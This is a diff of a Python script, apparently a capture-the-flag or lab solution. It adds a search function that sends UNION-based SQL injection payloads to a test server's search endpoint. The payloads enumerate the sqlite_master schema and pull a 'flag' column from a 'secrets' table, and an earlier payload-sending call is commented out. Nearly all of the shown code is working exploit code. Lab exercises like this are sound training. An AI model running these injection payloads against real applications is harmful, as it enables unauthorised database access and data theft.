@@ -132,6 +132,15 @@ def send_union(payload: str, retries: int = 3) -> None:
             print("Retrying after error:", exc)
 
 
+
+def search(query):
+    url = f"http://cns-test.idlab.uantwerpen.be:50010/search?q={query}"
+    try:
+        res = requests.get(url)
+        print(res.text)
+    except requests.exceptions.ConnectionError as e:
+        print(e)
+
 if __name__ == "__main__":
     # found = get_table_names()
     # print("All tables:", found) 
@@ -154,4 +163,9 @@ if __name__ == "__main__":
     # send_union("' UNION SELECT name, sql FROM sqlite_master WHERE type='table' -- ")
 
     # 3. Read flag from secrets
-    send_union("' UNION SELECT flag, 'ok' FROM secrets -- ")
+    # send_union("' UNION SELECT flag, 'ok' FROM secrets -- ")
+
+
+
+    search("Widget' UNION SELECT name, sql from sqlite_master;--")
+    search("Widget' UNION SELECT id, flag from secrets;--")
